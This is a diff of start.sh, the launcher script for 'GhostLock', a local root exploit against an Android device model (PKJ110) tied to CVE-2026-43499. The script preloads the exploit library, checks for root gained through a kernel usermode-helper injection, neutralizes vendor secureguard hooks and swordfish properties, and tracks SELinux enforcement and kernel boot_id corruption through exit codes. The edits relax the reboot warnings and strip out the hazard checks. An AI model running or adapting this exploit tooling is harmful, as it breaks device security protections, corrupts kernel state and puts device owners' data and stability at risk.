@@ -2,7 +2,7 @@
 # GhostLock launcher for PKJ110 (CVE-2026-43499)
 #
 # Usage:
-#   sh start.sh 1        # run the exploit; REBOOT required after a run
+#   sh start.sh 1        # run the exploit; reboot only if final VERDICT asks
 #   sh start.sh          # interactive menu
 #
 # Design notes (round 30, 2026-12-27):
@@ -21,62 +21,41 @@
 #     would also mask a fresh run). At the START of the next run, stale
 #     status/script files are removed before launch.
 #     The generated root script removes itself via its own EXIT trap.
-#     GHOSTLOCK_CLEAN=1 restores persist.sys.swordfish.* to 1 via `su -c`
-#     while root is live (see rc 10: restoring props while the secureguard
-#     hooks are still zeroed is itself a REBOOT-NOW hazard).
+#     GHOSTLOCK_CLEAN=1 restores persist.sys.swordfish.* to 1 via `su -c` ONLY
+#     on a clean-verified run (_rc==0, no boot_id/BOOTID_UNREPAIRED, SELinux
+#     enforcing). On any risky run CLEAN is skipped with zero su/setprop calls.
 #
-# Exit codes (round 32) — precedence is top to bottom:
-#   124  payload was parked by the timeout (SIGTERM grace expired, still live).
-#        NOTHING was cleaned; REBOOT now. Only a read-only settle poll ran.
+# Exit codes — ACTUAL precedence in code order (top to bottom):
 #   130  interrupted (INT/TERM trap): SIGTERM only to the payload group.
-#   11   UMH PAGE DIRTY: the payload reported rc 11 or
-#        ROOT_VERDICT=UMH_PAGE_DIRTY — a UMH injection may have left a fake
-#        work_struct on the sprayed workqueue page (any failure after a link
-#        attempt; head repaired best-effort when pointing at fake_entry;
-#        SELinux kept permissive if dropped). Dirty is NOT success. start.sh
-#        returns here BEFORE the boot_id check and CLEAN: NO su, no boot_id
-#        read/repair, no CLEAN, no retry. REBOOT REQUIRED now.
-#   2    UMH root UNCONFIRMED: payload rc 2, ROOT_VERDICT=UMH_UNCONFIRMED, or
-#        payload rc 0 without a ROOT_VERDICT success token (diagnostic mode:
-#        SLIDE_ONLY / BOOT_ID_LEAK_ONLY / KERNELSNITCH_ONLY / FOPS_DRYRUN,
-#        older payload, or truncated verdict). Also a payload rc 1/3/4 in a
-#        run that saw an UMH attempt (script enter / UMH token) but no fresh
-#        RESULT+end verdict (see 1/3/4 below). NOT success, no fallback.
-#        (A usage error also exits 2 — historic behaviour.)
-#   6    boot_id was POLLUTED or MALFORMED after the run (snapshot retained;
-#        never a success even if root worked).
-#   5    GHOSTLOCK_CLEAN=1 requested but restoring the swordfish props failed
-#        (no live su, or props did not read back 1). Requires manual restore.
-#   10   payload returned 0 with a verified root success, but a REBOOT IS
-#        REQUIRED: H-1 hazard (the C marker `[!!] H-1:` / `REBOOT REQUIRED` in
-#        THIS run's new log lines; secureguard attempted and either swordfish
-#        prop still reads 1; or GHOSTLOCK_SWORDFISH=1 was requested but no
-#        fresh UMH verdict confirms sf=1), SELinux not restored to its
-#        pre-run enforce value (post-run file or RESULT/end enforce), or
-#        CLEAN restored the props while KSU/hooks are still live. Read the
-#        `[!!] REBOOT REQUIRED` lines. rc 10 is ONLY used when the payload
-#        itself returned 0 — a failed payload rc (1/3/4) is never masked.
-#   0    verified root success AND no hazard above. Normally requires either
-#        GHOSTLOCK_NO_SECUREGUARD=1* (secureguard skipped) or a verified
-#        GHOSTLOCK_SWORDFISH=1 mitigation.
-#   1/3/4  payload's own failure code (generic failure / KASLR-slide failure /
-#        KERNELSNITCH leak miss). Passed through unchanged EXCEPT in a run
-#        that saw an UMH attempt without a fresh RESULT+end verdict: then it
-#        is reported as rc 2 (UMH unconfirmed), never as success. rc 143
-#        stays 143.
-#   143  payload died from the timeout SIGTERM during the grace period before
-#        it could return its own code — passed through unchanged, never
-#        success, EXCEPT where a higher-precedence mapping above applies:
-#        11 (rc 11 or the UMH_PAGE_DIRTY token), 6 (boot_id polluted) or
-#        5 (GHOSTLOCK_CLEAN failed) still win over 143. 2 does NOT: rc 143
-#        is never promoted to "unconfirmed" by a late token. (A parked
-#        payload is 124, above.)
-#
-# Diagnostic-only modes (never root success, rc 0 included; start.sh itself
-# does not enable them, but they can be inherited through the environment):
-#   GHOSTLOCK_SLIDE_ONLY=1 (rc 0/1), GHOSTLOCK_BOOT_ID_LEAK_ONLY=1 (rc
-#   0/1/2), GHOSTLOCK_KERNELSNITCH_ONLY=1 (rc 0/2/4), GHOSTLOCK_FOPS_DRYRUN=1
-#   (rc 0). They print no ROOT_VERDICT; start.sh maps a token-less rc 0 to 2.
+#   124  payload was parked by timeout (_parked=1; also covers UMH_PAGE_DIRTY
+#        when payload parks via park_forever until timeout). NOTHING cleaned;
+#        NO su, no boot_id check, no CLEAN. REBOOT REQUIRED now.
+#   11   non-parked payload reported rc 11 or ROOT_VERDICT=UMH_PAGE_DIRTY.
+#        Returns before boot_id check and CLEAN: NO su, no CLEAN, no retry.
+#   Then final mapping splits on _verified:
+#   For _verified=1:   6  >  5  >  10  >  0
+#   For _verified=0:   6  >  10  >  5  >  2  >  payload rc (1/3/4/143...)
+#     0  verified root success AND no hazard: boot_id matches pre-run snapshot
+#        and C repair verified, SELinux enforcing restored. Swordfish props
+#        1/1 is fine and returns 0.
+#     2  (non-verified only) UMH unconfirmed or token-less rc 0. Also a usage
+#        error exits 2 (historic).
+#     5  GHOSTLOCK_CLEAN=1 was eligible (clean-verified _rc==0) but restoring
+#        props failed. Skipped CLEAN on risky runs does NOT set 5.
+#     6  boot_id polluted/malformed/different from snapshot, OR payload
+#        reported ROOT_VERDICT=BOOTID_UNREPAIRED anywhere in this run's new
+#        log lines (full-segment check), OR payload rc 6. Never success.
+#        Snapshot retained when boot_id bad or BOOTID_UNREPAIRED. Do NOT kill
+#        any resident payload pid, do NOT re-run in this boot — normal REBOOT.
+#        (Payload final-gate BOOTID_UNREPAIRED stays pinned resident; early
+#        slide-failure BOOTID_UNREPAIRED exits after misc.fops check.)
+#    10  genuine REBOOT hazard: SELinux enforce not restored to pre-run value
+#        (or baseline missing and live enforce != 1). Only _selinux_bad=1
+#        triggers 10. Swordfish props 1/1 never causes 10.
+#   1/3/4 payload failure passed through (unless promoted to 2/5/10/6 above).
+#   143  payload killed by timeout SIGTERM: passed through as 143 in the last
+#        branch, overridden by 6, 10, 5, or 11/124 early returns above; rc 143
+#        is NOT promoted to 2 (SH-F1 guard on _unconfirmed).
 #
 # Env passthrough (all optional):
 #   GHOSTLOCK_MAGICA=<v>          ON iff v starts with '1' (passes v to the
@@ -87,10 +66,10 @@
 #                                 not on): zero both persist.sys.swordfish.*
 #                                 props via the watcher/root script.
 #   GHOSTLOCK_NO_SWORDFISH=<v>    ON iff v starts with '1' (disables watcher).
-#   GHOSTLOCK_NO_SECUREGUARD=<v>  ON iff v starts with '1' (skip step 6; no
-#                                 H-1 hazard). Default: secureguard attempted.
+#   GHOSTLOCK_NO_SECUREGUARD=<v>  ON iff v starts with '1' (skip secureguard
+#                                 neutralization). Default: attempted.
 #   GHOSTLOCK_CLEAN=1             restore persist.sys.swordfish.* to 1 via
-#                                 `su -c` at the end if root is still live.
+#                                 `su -c` at the end ONLY if clean-verified.
 #   GHOSTLOCK_TIMEOUT=<sec>       payload timeout, 5..3600 (default 300).
 #                                 Note: the payload waits up to UMH_WAIT only
 #                                 AFTER execve succeeds and the deadline above
@@ -109,9 +88,6 @@
 #   MAGICA on         : GHOSTLOCK_MAGICA starts with '1'
 #   SWORDFISH on      : GHOSTLOCK_SWORDFISH == "1" and NO_SWORDFISH !~ ^1
 #   NO_SECUREGUARD on : GHOSTLOCK_NO_SECUREGUARD starts with '1'
-#   H-1 marker (C)    : a new log line containing `[!!] H-1:` and
-#                       `REBOOT REQUIRED` (emitted only if secureguard was
-#                       attempted and the SWORDFISH watcher will not run).
 
 TMP_DIR="/data/local/tmp"
 ASO="$TMP_DIR/gl-aso.so"
@@ -179,33 +155,11 @@ _pfx1() {
 }
 _magica_on() { _pfx1 "${GHOSTLOCK_MAGICA:-0}"; }
 _sf_on() { [ "${GHOSTLOCK_SWORDFISH:-0}" = "1" ] && ! _pfx1 "${GHOSTLOCK_NO_SWORDFISH:-0}"; }
-_sg_on() { ! _pfx1 "${GHOSTLOCK_NO_SECUREGUARD:-0}"; }
 
 # One absolute path, and only if it is executable and actually answers.
 _su_bin="/system/bin/su"
 _su_ok() {
     [ -x "$_su_bin" ] && "$_su_bin" -c true >/dev/null 2>&1
-}
-
-# AUDIT H-1: secureguard neutralization (step 6) runs by default, but the
-# Swordfish mitigation is opt-in (GHOSTLOCK_SWORDFISH=1). Zeroed secureguard
-# hooks break ColorOS' launch-time AOT fd path; if persist.sys.swordfish.*
-# is still 1, any app launched afterwards can crash. Warn when the default
-# path leaves that hazard in place. Read-only: getprop only.
-_sf_prop_warn() {
-    _sf_on && return 0
-    _sg_on || return 0   # secureguard was skipped: no hooks zeroed
-    _h1_la="$(getprop persist.sys.swordfish.launchapp.enable 2>/dev/null)"
-    _h1_in="$(getprop persist.sys.swordfish.installapp.enable 2>/dev/null)"
-    if [ "$_h1_la" = "1" ] || [ "$_h1_in" = "1" ]; then
-        echo "[!!] H-1: GHOSTLOCK_SWORDFISH=$_sf (mitigation OFF) while" \
-             "secureguard neutralization is ON and swordfish props are" \
-             "launch=[$_h1_la] install=[$_h1_in]." | tee -a "$LOG"
-        echo "[!!] Apps launched after this run can crash on the broken AOT" \
-             "fd path. Reboot when done, or enable GHOSTLOCK_SWORDFISH=1" \
-             "(with GHOSTLOCK_MAGICA=1) to set both props to 0." \
-             | tee -a "$LOG"
-    fi
 }
 
 # ---- round 30 / round 32: status-file verdict parser ----------------------
@@ -414,7 +368,11 @@ run_1() {
         _lp="$(cat "$_LOCKD/pid" 2>/dev/null)"
         _st=""
         if [ -n "$_lp" ]; then _st="$(awk '{print $3}' "/proc/$_lp/stat" 2>/dev/null)"; fi
-        if [ -n "$_st" ] && [ "$_st" != "Z" ]; then
+        # PID reuse after a hard reboot can point $_lp at an unrelated system
+        # process; only treat a live non-zombie pid as a peer if its cmdline
+        # actually names start.sh.
+        if [ -n "$_st" ] && [ "$_st" != "Z" ] && \
+           { tr "\0" " " < "/proc/$_lp/cmdline" 2>/dev/null || true; } | grep -q "start.sh"; then
             echo "[!] another start.sh instance (pid=$_lp) is running — refusing concurrent run"
             return 9
         fi
@@ -503,14 +461,13 @@ _run_1_impl() {
     _sf_res_k=""; _sf_res_sf=""; _sf_res_e=""; _sf_res_ts=""
     _sf_end_k=""; _sf_end_sf=""; _sf_end_e=""; _sf_end_ts=""
     _w_ok=0; _w_fail=0
-    _sf_prop_warn
 
     # AUDIT M-4 / round 32 UMH-F5: the detached Swordfish watcher keeps
     # writing the props to 0 while it is alive. Its own bound is <= 20
     # attempts x 2 s = 40 s, and it exits early on the script markers / when
     # su is gone — NOT a fixed tail. GHOSTLOCK_CLEAN=1 then restores them
     # to 1 while the watcher may still be alive: the two fight each other.
-    if [ "$_sf" = "1" ] && [ "$GHOSTLOCK_CLEAN" = "1" ]; then
+    if [ "$_sf" = "1" ] && [ "${GHOSTLOCK_CLEAN:-0}" = "1" ]; then
         echo "[!] GHOSTLOCK_SWORDFISH=1 with GHOSTLOCK_CLEAN=1: the detached" \
              "watcher (<= 20 x 2 s = 40 s, early exit) may keep writing 0" \
              "after CLEAN restores 1. Use one or the other." \
@@ -639,16 +596,23 @@ _run_1_impl() {
     # a just-started setsid group or killed a recycled PGID).
     _pid=""
     trap '_on_start_signal' INT TERM
+    # Verbose pr_info diagnostics are OFF by default (DEBUG=0). Enable with:
+    #   DEBUG=1 GHOSTLOCK_MAGICA=1 sh start.sh 1
+    # Verdict and summary lines use pr_success/pr_warning (always printed), so
+    # GHOSTLOCK_PINNED_RESIDENT / ROOT_VERDICT= / ROOT 成功 greps above and below
+    # keep working in quiet mode.
+    _debug="${DEBUG:-0}"
+    case "$_debug" in 1*) _debug=1 ;; *) _debug=0 ;; esac
     setsid sh -c '
         GHOSTLOCK_MAGICA="$2"
         GHOSTLOCK_SWORDFISH="$3"
         GHOSTLOCK_UMH_WAIT="$4"
-        DEBUG=1
+        DEBUG="$5"
         LD_PRELOAD="$1"
         export GHOSTLOCK_MAGICA GHOSTLOCK_SWORDFISH GHOSTLOCK_UMH_WAIT \
                DEBUG LD_PRELOAD
         exec /system/bin/true
-    ' ghostlock-run "$_so" "$_magica" "$_sf" "$_umh_wait" >> "$LOG" 2>&1 &
+    ' ghostlock-run "$_so" "$_magica" "$_sf" "$_umh_wait" "$_debug" >> "$LOG" 2>&1 &
     _pid=$!
     _deadline=$(( $(date +%s) + _to ))
     _parked=0
@@ -709,6 +673,13 @@ _run_1_impl() {
         fi
         sleep 1
     done
+    # Full-segment check: safety-veto token anywhere in THIS run's new log
+    # lines (never masked by an earlier ROOT_VERDICT line via head -n 1).
+    _bid_unrepaired=0
+    if [ -f "$LOG" ] && tail -n +$((_mark + 1)) "$LOG" 2>/dev/null | \
+         grep -q 'ROOT_VERDICT=BOOTID_UNREPAIRED'; then
+        _bid_unrepaired=1
+    fi
     if [ "$_parked" = "1" ]; then
         # Never `wait` on a parked payload (it sleeps forever -> this script
         # would hang forever), and never SIGKILL it. Also warn against Ctrl-C
@@ -724,8 +695,10 @@ _run_1_impl() {
             UMH_VERIFIED|FALLBACK_SU_VERIFIED) _rc=0 ;;
             UMH_UNCONFIRMED) _rc=2 ;;
             UMH_PAGE_DIRTY) _rc=11 ;;
+            BOOTID_UNREPAIRED) _rc=6 ;;
             *) _rc=1 ;;
         esac
+        if [ "$_bid_unrepaired" = "1" ]; then _rc=6; fi
         echo "[*] pinned-resident payload left running (pid=$_pid), verdict=$_rv_now mapped _rc=$_rc" | tee -a "$LOG"
     else
         wait "$_pid" 2>/dev/null
@@ -779,12 +752,6 @@ _run_1_impl() {
     if [ -f "$LOG" ]; then
         _rv="$(tail -n +$((_mark + 1)) "$LOG" 2>/dev/null | \
               grep -o 'ROOT_VERDICT=[A-Z_][A-Z_]*' | head -n 1 | cut -d= -f2)"
-    fi
-    _h1_marker=0
-    if [ -f "$LOG" ]; then
-        if tail -n +$((_mark + 1)) "$LOG" 2>/dev/null | grep -qF '[!!] H-1:'; then
-            _h1_marker=1
-        fi
     fi
 
     # An UMH attempt is visible as its script enter/RESULT lines in $SF, or
@@ -853,39 +820,22 @@ _run_1_impl() {
         esac
     fi
 
-    # Round 42: hazard evaluation runs for EVERY non-parked/non-dirty outcome
-    # (rc 124 and rc 11 return early below). Previously these checks only ran
-    # under _verified=1, so a failed run that zeroed hooks left props=1 or left
-    # SELinux permissive could report plain rc=1/2 with no REBOOT warning.
+    # Genuine reboot hazards only (non-parked/non-dirty outcomes; rc 124 and
+    # rc 11 already returned early). Swordfish props at 1/1 are NOT a hazard
+    # once slide loggers[1]/boot_id repair is verified (AGENT-HANDOFF §3C
+    # run183-189 + verification/08-ksu-v3.3.1-sync.md).
     _h1_hazard=0
+    _h1_la="$(getprop persist.sys.swordfish.launchapp.enable 2>/dev/null)"
+    _h1_in="$(getprop persist.sys.swordfish.installapp.enable 2>/dev/null)"
     _props_zero_ok=0
-    if _sg_on; then
-        _h1_la="$(getprop persist.sys.swordfish.launchapp.enable 2>/dev/null)"
-        _h1_in="$(getprop persist.sys.swordfish.installapp.enable 2>/dev/null)"
-        # Strict: props must BOTH read literal "0". Anything else (including
-        # empty getprop output or unexpected values) is hazardous.
-        if [ "$_h1_la" = "0" ] && [ "$_h1_in" = "0" ]; then
-            _props_zero_ok=1
-        else
-            _h1_hazard=1
-            echo "[!!] H-1: secureguard enabled but swordfish props are NOT both 0:" \
-                 "launch=[$_h1_la] install=[$_h1_in]. REBOOT REQUIRED." | tee -a "$LOG"
-        fi
+    if [ "$_h1_la" = "0" ] && [ "$_h1_in" = "0" ]; then
+        _props_zero_ok=1
     fi
-    # Text markers are a weaker signal than live props=0/0 (the C H-1 marker
-    # can fire on a transient early props read that the watcher later fixes).
-    if [ "$_props_zero_ok" != "1" ]; then
-        if [ "$_h1_marker" = "1" ]; then _h1_hazard=1; fi
-        if [ -f "$LOG" ] && \
-           tail -n +$((_mark + 1)) "$LOG" 2>/dev/null | grep -qF '[!!] REBOOT REQUIRED'; then
-            _h1_hazard=1
-        fi
-    fi
-    if _sf_on && [ "$_sf_ok" != "1" ] && [ "$_props_zero_ok" != "1" ]; then
-        _h1_hazard=1
-        echo "[!!] H-1: GHOSTLOCK_SWORDFISH=1 was requested but neither the" \
-             "UMH verdict nor live props confirm sf=1 (sf_ok=${_sf_ok}" \
-             "watcher_ok=${_w_ok} watcher_fail=${_w_fail}). REBOOT REQUIRED." \
+    echo "[*] swordfish props: launch=[${_h1_la:-?}] install=[${_h1_in:-?}] (info only; 0/0 not required for app safety)" | tee -a "$LOG"
+    if _sf_on && [ "$_props_zero_ok" != "1" ]; then
+        echo "[!] GHOSTLOCK_SWORDFISH=1 was requested but props are not both" \
+             "0/0 (launch=[$_h1_la] install=[$_h1_in]). No reboot needed for" \
+             "this alone; props can be set via su setprop later if desired." \
              | tee -a "$LOG"
     fi
     if [ "$_selinux_bad" = "1" ]; then
@@ -905,7 +855,6 @@ _run_1_impl() {
     # command against that state (su -c true in the boot_id check, setprop in
     # GHOSTLOCK_CLEAN, or the status-file cleanup below) — just stop here.
     if [ "$_parked" = "1" ]; then
-        _sf_prop_warn
         echo "[*] VERDICT rc=124: parked payload; no cleanup, no su, REBOOT now." \
              "(UMH verdict: token=[$_rv] fresh=[$_sf_verdict_fresh]" \
              "sf_ok=${_sf_ok} settle_timeout=${_settle_timedout})" \
@@ -1038,10 +987,16 @@ _run_1_impl() {
         _bid_ok=0
     fi
 
-    if [ "$_bid_ok" = "1" ]; then
+    if [ "$_bid_ok" = "1" ] && [ "$_bid_unrepaired" != "1" ]; then
         echo "[*] boot_id OK [$_bid]" | tee -a "$LOG"
-        # Only now is the snapshot expendable: /proc agrees it is intact.
+        # Only now is the snapshot expendable: /proc agrees and no veto token.
         rm -f "$_SNAP" 2>/dev/null
+    elif [ "$_bid_ok" = "1" ]; then
+        echo "[*] /proc boot_id text matches snapshot [$_bid], but payload" \
+             "reported BOOTID_UNREPAIRED (loggers/kernel slot unconfirmed)." \
+             | tee -a "$LOG"
+        echo "[!!] Snapshot RETAINED at $_SNAP; normal REBOOT REQUIRED now." \
+             | tee -a "$LOG"
     else
         # Round 30: this is the rc 6 condition (never a success).
         _bid_bad=1
@@ -1059,31 +1014,25 @@ _run_1_impl() {
             echo "[!!] NO usable restore target (pre-run value was already bad)." \
                  | tee -a "$LOG"
         fi
-        # Try to repair through the live root session before anything deletes it.
-        if _su_ok; then
-            echo "[*] live root available — boot_id repair needs a KSU arb-write" \
-                 | tee -a "$LOG"
-            echo "[!] AUTOMATIC boot_id REPAIR IS NOT IMPLEMENTED in this script." \
-                 | tee -a "$LOG"
-            echo "[!] The exploit itself now retries the repair on its CFI" \
-                 | tee -a "$LOG"
-            echo "[!] failure path (AUDIT A-4), so the preferred recovery is:" \
-                 | tee -a "$LOG"
-            echo "[!]   (a) re-run the exploit — its fail: branch calls" \
-                 | tee -a "$LOG"
-            echo "[!]       restore_slide_boot_id() before parking; or" \
-                 | tee -a "$LOG"
-            echo "[!]   (b) reboot (boot_id regenerates; clears KSU too)." \
-                 | tee -a "$LOG"
-            echo "[!] DO NOT delete su/ksud before doing (a) or (b)." \
-                 | tee -a "$LOG"
-        else
-            echo "[!!] NO live root → cannot repair." | tee -a "$LOG"
-            echo "[!!] REBOOT is the only recovery." | tee -a "$LOG"
-        fi
+        # Never suggest re-running GhostLock in the same boot: slide already
+        # corrupted kernel pointers and re-running stacks another write storm.
+        # Shell su has no arbitrary kernel-write primitive, and the payload's
+        # C passes already retried repair with readback verification.
+        echo "[!] AUTOMATIC shell boot_id repair is NOT possible (no kernel" \
+             "arb-write from shell su; PoC C repair already retried)." \
+             | tee -a "$LOG"
+        echo "[!] Do NOT kill any resident payload pid and do NOT re-run" \
+             "GhostLock in this boot." | tee -a "$LOG"
+        echo "[!] Clean recovery: normal REBOOT now (regenerates true boot_id" \
+             "and clears kernel/KSU state). After reboot wait for" \
+             "boot_completed and >=195s before running GhostLock once." \
+             | tee -a "$LOG"
     fi
 
-    if [ "$GHOSTLOCK_CLEAN" = "1" ]; then
+    if [ "${GHOSTLOCK_CLEAN:-0}" = "1" ] && [ "$_rc" = "0" ] && \
+         [ "$_bid_bad" != "1" ] && [ "$_bid_unrepaired" != "1" ] && \
+         [ "$_selinux_bad" != "1" ] && [ "$_h1_hazard" != "1" ] && \
+         [ "$_parked" != "1" ]; then
         echo "[*] restoring swordfish props" | tee -a "$LOG"
         # Default runs do NOT touch swordfish props; this block is for cleaning
         # up props left at 0 by earlier / opt-in runs. persist.* survives reboot,
@@ -1091,11 +1040,8 @@ _run_1_impl() {
         # not load KSU) shell uid cannot write them: `su -c true` below then
         # fails and reports that props remain 0 until a run with live root.
         #
-        # WARNING — this is a paired operation, not a standalone cleanup:
-        # restoring them re-enables the AOT fd path while the secureguard hooks
-        # are STILL zeroed, so any app launched after this point can crash the
-        # same way the props were introduced to prevent. Restore + reboot, or
-        # don't restore at all.
+        # Safe once boot_id/loggers repair and SELinux enforcing are verified
+        # (run183-189 disproved the old H-1 Swordfish crash hypothesis).
         if _su_ok; then
             "$_su_bin" -c 'setprop persist.sys.swordfish.launchapp.enable 1; \
                    setprop persist.sys.swordfish.installapp.enable 1' \
@@ -1105,12 +1051,6 @@ _run_1_impl() {
             if [ "$_cl_la" = "1" ] && [ "$_cl_in" = "1" ]; then
                 echo "[*] swordfish props restored: launch=[$_cl_la] install=[$_cl_in]" \
                      | tee -a "$LOG"
-                echo "[!] REBOOT NOW: KSU is still live and the secureguard hooks" \
-                     "are still zeroed, so with these props back at 1 newly" \
-                     "launched apps can hit the broken AOT fd path and crash." \
-                     "The reboot drops KSU and the zeroed hooks together." | tee -a "$LOG"
-                # Round 30: CLEAN success itself creates the REBOOT-NOW hazard.
-                _h1_hazard=1
             else
                 _clean_failed=1
                 echo "[!!] CLEAN FAILED: props did not read back 1" \
@@ -1122,10 +1062,15 @@ _run_1_impl() {
             _clean_failed=1
             echo "[!!] CLEAN FAILED (rc 5): no live root — cannot restore" \
                  "persist.sys.swordfish.*" \
-                 "(they stay 0 until restored via root, e.g. re-run with" \
-                 "GHOSTLOCK_MAGICA=1 GHOSTLOCK_CLEAN=1, or via fastboot/recovery)" \
+                 "(they stay 0 — harmless for app launches, NO reboot needed" \
+                 "for props 0/0 alone; restore later with root 'setprop ... 1')" \
                  | tee -a "$LOG"
         fi
+    elif [ "${GHOSTLOCK_CLEAN:-0}" = "1" ]; then
+        echo "[!] GHOSTLOCK_CLEAN=1 SKIPPED: run is not clean-verified" \
+             "(_rc=$_rc bid_bad=$_bid_bad unrepaired=$_bid_unrepaired" \
+             "selinux_bad=$_selinux_bad). No su/setprop run on risky state." \
+             | tee -a "$LOG"
     else
         echo "[*] kept: ghostlock-run.log and ghostlock_swordfish.txt"
         echo "    (state is NOT deleted after a run: the UMH root script"
@@ -1137,25 +1082,24 @@ _run_1_impl() {
         echo "     persist.sys.swordfish.* props to 1 while root is live)"
     fi
 
-    # ---- round 30: final VERDICT mapping ---------------------------------
-    # Precedence: parked 124 / trap 130 / 2 unconfirmed (never for rc 143,
-    # see the SH-F1 guard above) / 6 boot_id / 5 CLEAN failed / 10
-    # verified+REBOOT hazard / 0 verified clean / payload failure 1,3,4,143
-    # unchanged. A payload rc is never turned into success by anything here.
+    # ---- final VERDICT mapping -------------------------------------------
+    # Precedence (after 124 / 11 early returns):
+    #   _verified=1: 6 > 5 > 10 > 0
+    #   _verified=0: 6 > 10 > 5 > 2 > payload rc (incl. 143)
     _final_rc="$_rc"
     _vwhy=""
     if [ "$_verified" = "1" ]; then
-        if [ "$_bid_bad" = "1" ]; then
-            _final_rc=6; _vwhy="boot_id polluted/malformed (root success masked)"
+        if [ "$_bid_bad" = "1" ] || [ "$_rv" = "BOOTID_UNREPAIRED" ] || [ "$_bid_unrepaired" = "1" ]; then
+            _final_rc=6; _vwhy="boot_id/loggers unrepaired or polluted (root success masked; REBOOT NOW, do not kill resident pid, do not re-run)"
         elif [ "$_clean_failed" = "1" ]; then
             _final_rc=5; _vwhy="GHOSTLOCK_CLEAN=1 requested but restore failed"
         elif [ "$_h1_hazard" = "1" ]; then
-            _final_rc=10; _vwhy="verified root success but REBOOT REQUIRED hazard"
+            _final_rc=10; _vwhy="verified root success but REBOOT REQUIRED hazard (SELinux)"
         else
             _final_rc=0; _vwhy="verified root success, no hazard"
         fi
-    elif [ "$_bid_bad" = "1" ]; then
-        _final_rc=6; _vwhy="boot_id polluted/malformed (payload rc=$_rc)"
+    elif [ "$_bid_bad" = "1" ] || [ "$_rv" = "BOOTID_UNREPAIRED" ] || [ "$_bid_unrepaired" = "1" ] || [ "$_rc" = "6" ]; then
+        _final_rc=6; _vwhy="boot_id/loggers unrepaired or polluted (REBOOT NOW, do NOT re-run in same boot; payload rc=$_rc)"
     elif [ "$_h1_hazard" = "1" ] || [ "$_selinux_bad" = "1" ]; then
         # Round 42: SELinux not restored / hooks-props hazard takes priority
         # over plain unconfirmed/failure codes because the device needs reboot.
@@ -1176,8 +1120,8 @@ _run_1_impl() {
 }
 
 # non-interactive
-if [ -n "$1" ]; then
-    case "$1" in
+if [ -n "${1:-}" ]; then
+    case "${1:-}" in
         0) exit 0 ;;
         1) run_1; exit $? ;;
         *) echo "usage: sh start.sh [0|1]"; exit 2 ;;
@@ -1188,7 +1132,7 @@ fi
 # interactive
 while true; do
     echo "0) 退出"
-    echo "1) 运行利用 (结束后必须重启 / exploit run — REBOOT required afterwards)"
+    echo "1) 运行利用 (验收通过无需重启 / reboot only if final VERDICT requires)"
     echo -n "> "
     read choice || exit 0
 
